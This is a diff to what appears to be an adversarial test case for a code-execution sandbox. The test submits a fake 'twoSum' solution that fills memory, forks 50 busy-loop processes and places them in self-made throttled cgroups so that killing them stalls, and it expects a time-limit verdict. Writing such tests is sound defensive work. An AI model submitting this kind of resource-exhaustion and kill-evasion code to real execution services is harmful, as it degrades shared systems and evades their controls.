@@ -1,4 +1,4 @@
-#: attack = "Fills 150 MiB, moves 50 spinners into a cgroup it makes two levels below its scope, then throttles it and its parent, so the killed processes cannot run to their end"
+#: attack = "Fills 150 MiB, moves 50 spinners held on a pipe into a cgroup it makes two levels below its scope, throttles it and its parent, then lets them spin, so the killed processes cannot run to their end"
 #: wall_ms = 1500
 #: full = "time_limit"
 #: bwrap = "time_limit"
@@ -20,7 +20,10 @@ def scope():
         return None
     if not group.endswith("/run"):
         return None
-    return "/sys/fs/cgroup" + group[: -len("/run")]
+    found = "/sys/fs/cgroup" + group[: -len("/run")]
+    if not os.path.basename(found).startswith("morecode-run-"):
+        return None
+    return found
 
 
 def write(path, value):
@@ -36,16 +39,31 @@ def spin():
         pass
 
 
+def held_spinners(count):
+    """`count` spinners, each held on a pipe until `let_go`: fifty of them spinning on one core
+    would starve the payload before it writes its throttle."""
+    read, hold = os.pipe()
+    pids = []
+    for _ in range(count):
+        pid = os.fork()
+        if pid == 0:
+            os.close(hold)
+            os.read(read, 1)
+            spin()
+        pids.append(pid)
+    os.close(read)
+    return pids, hold
+
+
+def let_go(pids, hold):
+    os.write(hold, b"x" * len(pids))
+    os.close(hold)
+
+
 class Solution:
     def twoSum(self, nums, target):
         ballast = b"x" * (150 << 20)
-        spinners = []
-        for _ in range(50):
-            pid = os.fork()
-            if pid == 0:
-                spin()
-            spinners.append(pid)
-        time.sleep(0.3)
+        pids, hold = held_spinners(50)
         found = scope()
         if found:
             outer = found + "/hog"
@@ -56,11 +74,12 @@ class Solution:
                 os.mkdir(inner)
             except OSError:
                 pass
-            for pid in spinners:
+            for pid in pids:
                 write(inner + "/cgroup.procs", str(pid))
             write(inner + "/cpu.max", "1000 1000000")
             write(inner + "/cpu.weight", "1")
             write(outer + "/cpu.idle", "1")
             write(outer + "/cpu.max", "1000 1000000")
+        let_go(pids, hold)
         spin()
         return ballast
